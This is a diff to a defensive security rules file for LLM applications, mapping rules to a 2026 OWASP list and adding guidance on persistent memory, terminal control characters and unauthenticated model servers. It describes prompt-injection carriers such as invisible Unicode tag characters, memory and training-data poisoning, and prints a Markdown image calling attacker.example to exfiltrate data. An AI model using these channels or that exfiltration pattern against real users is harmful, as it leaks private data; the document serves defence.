@@ -1,6 +1,6 @@
 # LLM Application Security Rules
 
-Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC 62443-4-1
+Aligned with: OWASP Top 10 for LLM Applications 2026 · EU AI Act · GDPR · IEC 62443-4-1
 
 ---
 
@@ -9,8 +9,8 @@ Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC
 > function calling, model-generated content shown to users, or model hosting.
 > Writing code **with** an AI coding agent is covered by `ai-agent-security.md`.
 > Global security rules always apply — see `security.md`. Personal data: `privacy-gdpr.md`.
-> The EU AI Act notes in Section 10 are orientation, not legal advice. Last reviewed: 2026-12-21
-> (Section 5: 2026-12-23; Sections 2, 4, 11 and 12: 2026-12-24)
+> The EU AI Act notes in Section 10 are orientation, not legal advice. Last reviewed: 2026-12-25
+> (compared with the 2026 edition of the OWASP list; its numbers differ from the 2025 edition)
 
 ---
 
@@ -25,7 +25,7 @@ Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC
 
 ---
 
-## 2. PROMPT INJECTION (LLM01)
+## 2. PROMPT INJECTION (LLM01:2026)
 
 Any text that reaches the model can contain instructions: user messages, uploaded files, web pages,
 e-mails, retrieved documents, tool results ("indirect prompt injection"). There is no reliable way to
@@ -48,7 +48,7 @@ them in full:
   (U+E0000–U+E007F, which spell out ASCII text invisibly) and variation selectors
 - alt texts, document metadata, file names, hidden spreadsheet cells, speaker notes, e-mail headers,
   calendar invitation descriptions
-- text inside images, read by multimodal models
+- text inside images and speech in audio or video, read by multimodal models
 
 Rules:
 
@@ -109,16 +109,27 @@ then needs nothing else to succeed.
 - **NEVER** make the removal depend on the model judging the content harmless — that judgement is
   what the injection targets.
 
+### 2.3 Memory across sessions
+
+An assistant that remembers things between sessions turns one successful injection into a permanent one.
+
+- **NEVER** let content the model reads decide what goes into long-term memory. Store an entry only after
+  the user confirmed its exact text.
+- **ALWAYS** keep memory separate per user, show users what is stored and let them delete it.
+- **ALWAYS** pass stored entries to the model as data, like any other untrusted content.
+
 ---
 
-## 3. OUTPUT HANDLING (LLM05)
+## 3. OUTPUT HANDLING (LLM10:2026)
 
 Model output is user-controllable input to everything downstream.
 
 - **NEVER** pass model output to `eval`, a shell, SQL, a template engine or `innerHTML` unescaped.
 - **ALWAYS** request structured output for machine use and validate it against a strict schema —
   reject what does not fit instead of "repairing" it.
-- **ALWAYS** escape model output for the context it is rendered in (HTML, Markdown, logs).
+- **ALWAYS** escape model output for the context it is rendered in (HTML, Markdown, terminals, logs).
+- **ALWAYS** remove control characters (Unicode category `Cc`, except tab and line break) before output
+  reaches a terminal or a log file: escape sequences can erase or rewrite lines an operator reads.
 - **NEVER** auto-render images or links from model output to arbitrary hosts — a Markdown image like
   `![x](https://attacker.example/?d=<data>)` exfiltrates data the moment it is displayed.
 - **ALWAYS** filter the **rendered HTML**, not the Markdown text: render with raw HTML disabled, then
@@ -164,7 +175,7 @@ element.innerHTML = model_output                               # XSS
 
 ---
 
-## 4. TOOLS, FUNCTION CALLING & AGENCY (LLM06)
+## 4. TOOLS, FUNCTION CALLING & AGENCY (LLM03:2026)
 
 The model decides **which** tool to call with **which** arguments — an attacker who controls the
 input can make that decision. The tool layer is the security boundary.
@@ -275,10 +286,11 @@ server_name, tool_name = call.name.split(".", 1)
 
 ---
 
-## 5. SENSITIVE DATA, SYSTEM PROMPTS & PRIVACY (LLM02, LLM07)
+## 5. SENSITIVE DATA, HIDDEN CONTEXT & PRIVACY (LLM02:2026, LLM08:2026)
 
-- **NEVER** put secrets, API keys, internal URLs or authorization logic into the system prompt —
-  assume it will be extracted.
+- **NEVER** put secrets, API keys, internal URLs or authorization logic into anything the model receives:
+  system prompt, developer instructions, tool and function schemas, retrieved policy text. Assume that all
+  of it can be extracted.
 - **ALWAYS** send the model only the data the task needs; redact or pseudonymise personal data first
   (`privacy-gdpr.md`).
 - **ALWAYS** scan the **complete** content for secrets and personal data before any part of it is sent,
@@ -291,7 +303,7 @@ server_name, tool_name = call.name.split(".", 1)
   feature.
 - **ALWAYS** check the provider contract before sending personal data: data processing agreement,
   no training on your data, retention period, processing region and transfers.
-- **ALWAYS** treat stored prompts, responses and chat histories as personal data: retention limits,
+- **ALWAYS** treat stored prompts, responses, reasoning traces and chat histories as personal data: retention limits,
   masking in logs, inclusion in access and deletion requests.
 - **NEVER** let a model make decisions with legal or similarly significant effects on a person without
   human review (GDPR Art. 22).
@@ -313,7 +325,7 @@ excerpt = SECRET.sub("[REDACTED]", text[:limit])
 
 ---
 
-## 6. RAG, EMBEDDINGS & VECTOR STORES (LLM08, LLM04)
+## 6. RAG, EMBEDDINGS & VECTOR STORES (LLM09:2026, LLM05:2026)
 
 - **ALWAYS** enforce access control **at retrieval time**: filter by tenant and by the user's
   permissions in the vector store query, before anything reaches the model.
@@ -323,46 +335,63 @@ excerpt = SECRET.sub("[REDACTED]", text[:limit])
   from embeddings.
 - **ALWAYS** control what enters the index: validate sources, record provenance, and review ingestion
   of untrusted content (poisoning: a planted document can carry instructions or false facts).
+- **ALWAYS** delete embeddings, stored text chunks and cached answers together with their source document,
+  and verify it — also when a person asks for erasure (`privacy-gdpr.md`). Protect backups of the vector
+  store like the documents themselves.
 
 ```python
-# ✅ DO — permission-filtered retrieval: the model only sees what the user may see
+# ✅ DO — the store returns only what the user may see (filter syntax depends on the store)
 def retrieve_context(user, query_embedding, store, k: int = 5) -> list:
-    candidates = store.search(
+    hits = store.search(
         query_embedding,
-        k=k * 10,
-        filter={"tenant_id": user.tenant_id},  # enforced by the store, not by the prompt
+        k=k,
+        filter={"tenant_id": user.tenant_id, "allowed_groups": {"$in": sorted(user.groups)}},
     )
-    allowed = [doc for doc in candidates if doc.allowed_groups & user.groups]
-    return allowed[:k]
+    # second layer: a filter the store ignores or misreads must not leak documents
+    return [doc for doc in hits if doc.tenant_id == user.tenant_id and doc.allowed_groups & user.groups]
+
+
+# ❌ DON'T — filter only afterwards and only by group: the best hits may all be forbidden, so the user
+#    gets nothing, and a group name such as "sales" can exist in several tenants
+hits = [doc for doc in store.search(query_embedding, k=k) if doc.allowed_groups & user.groups]
 ```
 
 ---
 
-## 7. MODEL SUPPLY CHAIN (LLM03)
+## 7. MODEL SUPPLY CHAIN & TRAINING DATA (LLM04:2026, LLM05:2026)
 
 - **ALWAYS** take models, adapters and datasets from verified publishers and pin them to an exact
-  version or content hash; record them in the SBOM.
+  version or content hash; record them in the SBOM. The pin covers tokenizer configuration and chat
+  templates too: a chat template is Jinja code that builds every prompt (remote code execution in a
+  loader: CVE-2024-34359).
 - **ALWAYS** prefer the `safetensors` format — pickle-based model files (`.bin`, `.pt`, `.pkl`) can
   execute code when loaded.
 - **NEVER** enable remote code execution when loading models (e.g., `trust_remote_code`) for models you
   have not reviewed.
+- **NEVER** feed user input, ratings or chat histories into training or fine-tuning without review — planted
+  examples can add hidden behaviour, and personal data in a model can hardly be deleted again.
 - Apply the dependency checklist (`ai-agent-security.md` Section 7) to model hubs, plugins and SDKs.
 
 ---
 
-## 8. MISINFORMATION & OVERRELIANCE (LLM09)
+## 8. MISINFORMATION & OVERRELIANCE (LLM07:2026)
 
 - **ALWAYS** show sources for factual answers generated from your data, and say when no source was found.
 - **ALWAYS** keep a human in the loop for medical, legal, financial and safety-relevant output.
+- **ALWAYS** check facts the model states against the system of record before code acts on them — amounts,
+  identifiers, status, or whether an earlier step succeeded. A confident wrong answer becomes a wrong action.
 - **ALWAYS** evaluate answer quality with a fixed test set before releasing prompt or model changes.
 
 ---
 
-## 9. UNBOUNDED CONSUMPTION (LLM10)
+## 9. UNBOUNDED CONSUMPTION (LLM06:2026)
 
 - **ALWAYS** limit input size, output tokens, tool-call depth and request duration.
 - **ALWAYS** enforce per-user and per-tenant quotas (requests, tokens, cost) and alert on spikes.
 - **ALWAYS** set a hard budget limit with the provider in addition to application limits.
+- **NEVER** make a self-hosted model server reachable without authentication. Common servers start without
+  any, and a built-in API key may cover only some of the endpoints: bind the server to the local host and
+  put a proxy in front that authenticates and forwards only the paths you need.
 
 ```python
 # ✅ DO — per-user daily token budget, checked before calling the model
@@ -423,21 +452,23 @@ Production systems keep the counter in a shared store (e.g., Redis) so all insta
 
 | ❌ Never | Reason |
 | --- | --- |
-| Prompt instructions as the only security control | Bypassed by prompt injection (LLM01) |
-| Model output into eval, shell, SQL or `innerHTML` | Code, command, SQL injection, XSS (LLM05) |
+| Prompt instructions as the only security control | Bypassed by prompt injection (LLM01:2026) |
+| Model output into eval, shell, SQL or `innerHTML` | Code, command, SQL injection, XSS (LLM10:2026) |
 | Auto-rendered images or links to arbitrary hosts | Data exfiltration via URLs |
 | Regex filtering of Markdown output | Bypassed by reference links, autolinks, raw HTML |
-| Generic tools (run SQL, shell, fetch any URL) | Excessive agency (LLM06) |
-| Missing tool policy or allowlist entry treated as "allow all" | Fail-open tool access (LLM06) |
-| Server or permission derived from parts of a model-produced tool name | Model chooses the target (LLM06) |
+| Generic tools (run SQL, shell, fetch any URL) | Excessive agency (LLM03:2026) |
+| Missing tool policy or allowlist entry treated as "allow all" | Fail-open tool access (LLM03:2026) |
+| Server or permission derived from parts of a model-produced tool name | Model chooses the target (LLM03:2026) |
 | Tool calls authorized by the service account instead of the user | Privilege escalation |
 | Consequential actions without user confirmation | Irreversible actions triggered by injection |
 | Private data, untrusted content and an outward channel in one request, unconfirmed | Data theft by injected instructions |
+| Long-term memory written from content the model read | One injection acts in every later session |
 | Recipients of send tools chosen by the model | Data exfiltration to the attacker's address |
-| Secrets or authorization logic in the system prompt | System prompt leakage (LLM07) |
-| Retrieval without tenant and permission filters | Cross-user data disclosure (LLM08) |
-| Pickle model files or `trust_remote_code` from unreviewed sources | Code execution on load (LLM03) |
-| No token, cost or rate limits | Denial of wallet (LLM10) |
+| Secrets or authorization logic in the system prompt, tool schemas or other context | Hidden context exposure (LLM08:2026) |
+| Retrieval without tenant and permission filters | Cross-user data disclosure (LLM09:2026) |
+| Pickle model files or `trust_remote_code` from unreviewed sources | Code execution on load (LLM04:2026) |
+| No token, cost or rate limits | Denial of wallet (LLM06:2026) |
+| Model server reachable without authentication | Use at your cost, manipulation of the server (LLM06:2026) |
 | Personal data to a provider without a processing agreement | GDPR violation |
 | Truncating or chunking before redacting | Secrets split at the boundary leave unredacted |
 | Sending user files to a remote model by default, without a preview | Disclosure the user did not choose |
@@ -446,4 +477,4 @@ Production systems keep the counter in a shared store (e.g., Redis) so all insta
 ---
 
 *Maintained by: H2FSpawn*
-*Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC 62443-4-1*
+*Aligned with: OWASP Top 10 for LLM Applications 2026 · EU AI Act · GDPR · IEC 62443-4-1*
